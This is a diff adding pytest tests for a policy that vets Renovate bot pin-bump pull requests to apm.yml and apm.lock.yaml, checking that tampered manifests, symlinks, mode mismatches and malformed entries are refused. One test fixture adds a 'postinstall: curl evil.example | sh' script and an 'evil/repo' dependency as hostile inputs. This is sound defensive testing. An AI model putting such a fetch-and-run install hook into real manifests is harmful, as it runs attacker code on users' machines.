@@ -528,20 +528,586 @@ def test_renovate_tag_pin_falls_back_on_extra_file_or_failed_proof(
 def test_non_tag_pin_lane_without_waive_still_requires_issue_and_evidence(
     monkeypatch: pytest.MonkeyPatch, verifier: str
 ) -> None:
-    """Automatic issue/evidence waiver is strictly tag-pin-only; other lanes without explicit `waive` keep both."""
-    monkeypatch.setattr(approvals, "moved_files", lambda _pull: [])
-    monkeypatch.setattr(approvals, "pin_target", lambda _pull: None)
-    monkeypatch.setattr(approvals, "merged_high", lambda _branch, _tags: [])
-    monkeypatch.setattr(approvals, "go_on", lambda _pull, _head, _loop: None)
-    loop = _renovate_tag_pin_policy(verifier=verifier)
-    pr = _bot_pr(
-        "apm.lock.yaml",
-        login="maintainer",
-        typename="User",
-        branch="renovate/agent-packages",
-        commit_author=None,
+    """Automatic subset tag-pin issue/evidence waiver is strictly tag-pin-only; non-tag-pin lanes without explicit
+    `waive` still require a linked issue and Evidence even on a real subset bump where `pin_target()` succeeds (F9)."""
+    placed = {ENG_A_SKILL: ("100644", BLOB_A), ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
     )
+    loop = _renovate_tag_pin_policy(verifier=verifier)
+    assert approvals.pin_target(pr) == TAG
     assert approvals.laning(pr, loop) is not None
     assert approvals.bot_waives(pr, loop) == set()
     found, _ = approvals.gated("merge", pr, None, loop)
     assert NO_ISSUE in found and _no_evidence() in found
+    if verifier == "required":
+        assert NO_REVIEW in found
+
+
+# --- F3: every selected package in apm.yml must be present & resolved at release commit in head lock ----------------
+
+
+def test_missing_or_stale_sibling_package_in_head_lock_is_refused(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Dropping a selected sibling package from head lock or leaving it at a stale commit refuses tag-pin (F3)."""
+    tagged = {
+        **TAGGED_TWO_SKILLS,
+        RES_LIMITS_SRC: ("100644", BLOB_LIMITS),
+        RES_HYGIENE_SRC: ("100644", BLOB_HYGIENE),
+    }
+    placed = {
+        ENG_A_SKILL: ("100644", BLOB_A),
+        ENG_A_EXTRA: ("100644", BLOB_A_EXTRA),
+        ENG_B_SKILL: ("100644", BLOB_B),
+        RES_LIMITS: ("100644", BLOB_LIMITS),
+    }
+    eng_all = (".claude/skills/alpha", ENG_A_SKILL, ENG_A_EXTRA, ".claude/skills/beta", ENG_B_SKILL)
+    res_sub = (".claude/skills/agent-limits", RES_LIMITS)
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+
+    # 1. Sibling `resources` dropped from head lock
+    pr_dropped = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, include_resources=True, res_skills=["agent-limits"]),
+        head_manifest=_manifest(TAG, include_resources=True, res_skills=["agent-limits"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT, eng_deployed=eng_all, res_deployed=res_sub),
+        head_lock=_lock(TAG, TAGGED, eng_deployed=eng_all, res_deployed=None),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=tagged,
+    )
+    assert approvals.pin_target(pr_dropped) is None
+
+    # 2. Sibling `resources` left at stale commit in head lock
+    stale_res_lock = _lock(TAG, TAGGED, eng_deployed=eng_all) + (
+        "- repo_url: kzarzycki/agent-skills\n"
+        "  name: resources\n"
+        "  host: github.com\n"
+        f"  resolved_commit: {OLD_COMMIT}\n"
+        f"  resolved_ref: {OLD_TAG.replace('engineering-', 'resources-')}\n"
+        "  virtual_path: resources\n"
+        "  deployed_files:\n"
+        "  - .claude/skills/agent-limits\n"
+        f"  - {RES_LIMITS}\n"
+    )
+    pr_stale = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, include_resources=True, res_skills=["agent-limits"]),
+        head_manifest=_manifest(TAG, include_resources=True, res_skills=["agent-limits"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT, eng_deployed=eng_all, res_deployed=res_sub),
+        head_lock=stale_res_lock,
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=tagged,
+    )
+    assert approvals.pin_target(pr_stale) is None
+
+
+# --- F5: reject unrelated apm.yml / apm.lock.yaml edits and duplicate YAML keys -------------------------------------
+
+
+@pytest.mark.parametrize(
+    "head_extra",
+    [
+        "scripts:\n  postinstall: curl evil.example | sh\n",
+        "name: hijacked\n",
+    ],
+    ids=["added-scripts", "added-top-level-key"],
+)
+def test_unrelated_manifest_edits_are_refused(
+    monkeypatch: pytest.MonkeyPatch, head_extra: str
+) -> None:
+    """Editing scripts: or any non-pin key in apm.yml refuses tag-pin (F5)."""
+    placed = {ENG_A_SKILL: ("100644", BLOB_A), ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]) + head_extra,
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr) is None
+
+
+def test_unrelated_dependency_in_manifest_or_lock_is_refused(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Adding an unrelated dependency to apm.yml or apm.lock.yaml, or editing non-generated lock fields, refuses
+    tag-pin (F5); changing generated apm_version in lock still passes."""
+    placed = {ENG_A_SKILL: ("100644", BLOB_A), ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+
+    # 1. Added unrelated dependency in apm.yml
+    pr_dep = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]) + "  - git: evil/repo\n    ref: main\n",
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr_dep) is None
+
+    # 2. Added unrelated dependency in apm.lock.yaml
+    extra_lock_dep = (
+        "- repo_url: evil/repo\n"
+        "  name: evil\n"
+        "  host: github.com\n"
+        "  resolved_commit: " + "9" * 40 + "\n"
+        "  resolved_ref: main\n"
+        "  virtual_path: evil\n"
+        "  deployed_files: []\n"
+    )
+    pr_lock_dep = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED) + extra_lock_dep,
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr_lock_dep) is None
+
+    # 3. Changed non-generated top-level field in apm.lock.yaml
+    pr_lock_top = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock="manifest_targets:\n- claude\n" + _lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr_lock_top) is None
+
+    # 4. Changed generated apm_version in apm.lock.yaml still passes
+    pr_apm_ver = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock="apm_version: 0.38.0\n" + _lock(OLD_TAG, OLD_COMMIT),
+        head_lock="apm_version: 0.39.2\n" + _lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr_apm_ver) == TAG
+
+
+def test_duplicate_yaml_keys_in_manifest_or_lock_are_refused(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Duplicate YAML mapping keys in apm.yml or apm.lock.yaml are rejected (F5)."""
+    placed = {ENG_A_SKILL: ("100644", BLOB_A), ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+    dup_manifest = "dependencies:\n  apm:\n  - git: evil/repo\n    ref: main\n" + _manifest(
+        TAG, eng_skills=["alpha"]
+    )
+    pr_dup_manifest = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=dup_manifest,
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr_dup_manifest) is None
+
+    dup_lock = _lock(TAG, TAGGED) + "lockfile_version: '2'\n"
+    pr_dup_lock = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=dup_lock,
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr_dup_lock) is None
+
+
+# --- F6: require SKILL.md entry point for every selected skill ------------------------------------------------------
+
+
+def test_selected_skill_without_skill_md_in_target_release_is_refused(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """If the target release drops alpha/SKILL.md while leaving alpha/helper.md, tag-pin refuses (F6)."""
+    tagged_no_skill_md = {
+        ENG_A_EXTRA_SRC: ("100644", BLOB_A_EXTRA),
+        ENG_B_SRC: ("100644", BLOB_B),
+    }
+    placed_only_extra = {ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_EXTRA, "status": "modified", "sha": BLOB_A_EXTRA},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT, eng_deployed=(".claude/skills/alpha", ENG_A_EXTRA)),
+        head_lock=_lock(TAG, TAGGED, eng_deployed=(".claude/skills/alpha", ENG_A_EXTRA)),
+        changed=changed,
+        head_placed=placed_only_extra,
+        base_placed=placed_only_extra,
+        tagged=tagged_no_skill_md,
+    )
+    assert approvals.pin_target(pr) is None
+
+
+# --- F7: verify git file mode (reject symlinks & mode mismatches) ---------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    ("head_mode", "tag_mode", "expect_pass"),
+    [
+        ("120000", "100644", False),  # symlink replacing regular file
+        ("100755", "100644", False),  # executable bit mismatch
+        ("100644", "100755", False),  # missing executable bit
+        ("120000", "120000", False),  # symlink even if both trees have 120000
+        ("100755", "100755", True),  # matching executable regular file
+    ],
+    ids=["symlink", "exec-mismatch", "non-exec-mismatch", "both-symlink", "matching-exec"],
+)
+def test_git_file_mode_is_verified(
+    monkeypatch: pytest.MonkeyPatch, head_mode: str, tag_mode: str, expect_pass: bool
+) -> None:
+    """Symlinks and executable-bit mismatches with identical blob SHAs are refused; matching 100755 passes (F7)."""
+    tagged = {
+        ENG_A_SRC: (tag_mode, BLOB_A),
+        ENG_A_EXTRA_SRC: ("100644", BLOB_A_EXTRA),
+        ENG_B_SRC: ("100644", BLOB_B),
+    }
+    placed = {
+        ENG_A_SKILL: (head_mode, BLOB_A),
+        ENG_A_EXTRA: ("100644", BLOB_A_EXTRA),
+    }
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=tagged,
+    )
+    assert approvals.pin_target(pr) == (TAG if expect_pass else None)
+
+
+def test_symlink_pin_file_is_refused(monkeypatch: pytest.MonkeyPatch) -> None:
+    """Replacing apm.yml with a symlink (120000) refuses tag-pin (F7)."""
+    placed = {
+        "apm.yml": ("120000", TAMPERED),
+        ENG_A_SKILL: ("100644", BLOB_A),
+        ENG_A_EXTRA: ("100644", BLOB_A_EXTRA),
+    }
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr) is None
+
+
+# --- F8: base-only lock ownership authorizes removals ONLY, never additions or modifications ------------------------
+
+
+@pytest.mark.parametrize("status", ["modified", "added"])
+def test_base_only_lock_ownership_cannot_authorize_modifications_or_additions(
+    monkeypatch: pytest.MonkeyPatch, status: str
+) -> None:
+    """If base lock lists unselected skill beta and head lock drops it, modifying or adding beta's deployed file
+    is refused even if its bytes match the tag (F8)."""
+    eng_base_with_beta = (
+        ".claude/skills/alpha",
+        ENG_A_SKILL,
+        ENG_A_EXTRA,
+        ".claude/skills/beta",
+        ENG_B_SKILL,
+    )
+    placed = {
+        ENG_A_SKILL: ("100644", BLOB_A),
+        ENG_A_EXTRA: ("100644", BLOB_A_EXTRA),
+        ENG_B_SKILL: ("100644", BLOB_B),
+    }
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+        {"filename": ENG_B_SKILL, "status": status, "sha": BLOB_B},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT, eng_deployed=eng_base_with_beta),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr) is None
+
+
+# --- F10: mutation-survivor regression tests ------------------------------------------------------------------------
+
+
+def test_manifest_selection_change_without_redeploy_is_refused(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Changing apm.yml selection (alpha -> alpha, beta) while keeping only alpha deployed is refused (F10)."""
+    placed = {ENG_A_SKILL: ("100644", BLOB_A), ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha", "beta"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr) is None
+
+
+def test_missing_base_manifest_refused_even_when_tag_ships_only_selected_skill(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Missing base apm.yml is refused for a subset even when alpha is the only skill the tag ships (F10)."""
+    tagged_only_a = {
+        ENG_A_SRC: ("100644", BLOB_A),
+        ENG_A_EXTRA_SRC: ("100644", BLOB_A_EXTRA),
+    }
+    placed = {ENG_A_SKILL: ("100644", BLOB_A), ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "added", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "added", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "added", "sha": BLOB_A},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=None,
+        head_manifest=_manifest(TAG, eng_skills=["alpha"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=tagged_only_a,
+    )
+    assert approvals.pin_target(pr) is None
+
+
+def test_retired_selected_skill_absent_from_tag_and_deployment_is_refused(
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    """Selecting [alpha, beta] on both base and head while beta is retired from both tag and deployment is refused (F10)."""
+    tagged_only_a = {
+        ENG_A_SRC: ("100644", BLOB_A),
+        ENG_A_EXTRA_SRC: ("100644", BLOB_A_EXTRA),
+    }
+    placed = {ENG_A_SKILL: ("100644", BLOB_A), ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=_manifest(OLD_TAG, eng_skills=["alpha", "beta"]),
+        head_manifest=_manifest(TAG, eng_skills=["alpha", "beta"]),
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=tagged_only_a,
+    )
+    assert approvals.pin_target(pr) is None
+
+
+# --- F11 & F2: repeated entries, full-package precedence, malformed apm lists, string & mapping subpaths -----------
+
+
+def test_selected_skills_repeated_entries_and_full_package_precedence() -> None:
+    """Repeated subset entries union; full-package entry takes precedence over subset in either order (F11)."""
+    repeated = (
+        "dependencies:\n"
+        "  apm:\n"
+        f"  - git: kzarzycki/agent-skills/engineering\n    ref: {TAG}\n    skills: [alpha]\n"
+        f"  - git: kzarzycki/agent-skills/engineering\n    ref: {TAG}\n    skills: [beta]\n"
+    )
+    assert approvals.selected_skills(repeated) == {"engineering": {"alpha", "beta"}}
+
+    full_first = (
+        "dependencies:\n"
+        "  apm:\n"
+        f"  - git: kzarzycki/agent-skills/engineering\n    ref: {TAG}\n"
+        f"  - git: kzarzycki/agent-skills/engineering\n    ref: {TAG}\n    skills: [alpha]\n"
+    )
+    assert approvals.selected_skills(full_first) == {"engineering": None}
+
+    subset_first = (
+        "dependencies:\n"
+        "  apm:\n"
+        f"  - git: kzarzycki/agent-skills/engineering\n    ref: {TAG}\n    skills: [alpha]\n"
+        f"  - git: kzarzycki/agent-skills/engineering\n    ref: {TAG}\n"
+    )
+    assert approvals.selected_skills(subset_first) == {"engineering": None}
+
+
+@pytest.mark.parametrize(
+    "bad_manifest",
+    [
+        "dependencies:\n  apm: not-a-list\n",
+        "dependencies:\n  apm: false\n",
+        "dependencies:\n  apm:\n  - git: kzarzycki/agent-skills/engineering\n    skills: alpha\n",
+        "dependencies:\n  apm:\n  - git: kzarzycki/agent-skills/engineering\n    skills: [a/b]\n",
+        "dependencies:\n  apm:\n  - git: kzarzycki/agent-skills/engineering/skills/alpha\n    skills: [beta]\n",
+        "dependencies:\n  apm:\n  - kzarzycki/agent-skills/engineering/extra\n",
+        "dependencies:\n  apm:\n  - kzarzycki/agent-skills/engineering/skills/alpha/extra\n",
+    ],
+    ids=[
+        "apm-string",
+        "apm-false",
+        "skills-string",
+        "skills-slash",
+        "subpath-with-skills",
+        "two-part-path",
+        "four-part-path",
+    ],
+)
+def test_selected_skills_rejects_malformed_apm_lists_and_paths(bad_manifest: str) -> None:
+    """Malformed dependencies.apm lists, skills fields, and unsupported pack paths raise ValueError/TypeError (F11)."""
+    with pytest.raises((ValueError, TypeError)):
+        approvals.selected_skills(bad_manifest)
+
+
+@pytest.mark.parametrize(
+    ("base_entry", "head_entry"),
+    [
+        (
+            f"kzarzycki/agent-skills/engineering/skills/alpha#{OLD_TAG}",
+            f"kzarzycki/agent-skills/engineering/skills/alpha#{TAG}",
+        ),
+        (
+            f"kzarzycki/agent-skills/engineering/skills/alpha.git#{OLD_TAG}",
+            f"kzarzycki/agent-skills/engineering/skills/alpha.git#{TAG}",
+        ),
+        (
+            {"git": "kzarzycki/agent-skills/engineering/skills/alpha", "ref": OLD_TAG},
+            {"git": "kzarzycki/agent-skills/engineering/skills/alpha", "ref": TAG},
+        ),
+    ],
+    ids=["string-subpath", "string-subpath-dot-git", "mapping-subpath"],
+)
+def test_subpath_string_and_mapping_forms_pass_pins_and_pin_target(
+    monkeypatch: pytest.MonkeyPatch,
+    base_entry: str | dict[str, str],
+    head_entry: str | dict[str, str],
+) -> None:
+    """Supported string and mapping `<pkg>/skills/<name>` subpath forms work end-to-end across selected_skills(),
+    pins(), and pin_target() (F2 & F11)."""
+    import yaml as _yaml
+
+    base_manifest = _yaml.safe_dump({"dependencies": {"apm": [base_entry]}})
+    head_manifest = _yaml.safe_dump({"dependencies": {"apm": [head_entry]}})
+    assert approvals.selected_skills(head_manifest) == {"engineering": {"alpha"}}
+    assert approvals.pins(head_manifest, TAG)
+
+    placed = {ENG_A_SKILL: ("100644", BLOB_A), ENG_A_EXTRA: ("100644", BLOB_A_EXTRA)}
+    changed = [
+        {"filename": "apm.yml", "status": "modified", "sha": TAMPERED},
+        {"filename": "apm.lock.yaml", "status": "modified", "sha": TAMPERED},
+        {"filename": ENG_A_SKILL, "status": "modified", "sha": BLOB_A},
+    ]
+    pr = _setup_subset_bump(
+        monkeypatch,
+        base_manifest=base_manifest,
+        head_manifest=head_manifest,
+        base_lock=_lock(OLD_TAG, OLD_COMMIT),
+        head_lock=_lock(TAG, TAGGED),
+        changed=changed,
+        head_placed=placed,
+        base_placed=placed,
+        tagged=TAGGED_TWO_SKILLS,
+    )
+    assert approvals.pin_target(pr) == TAG
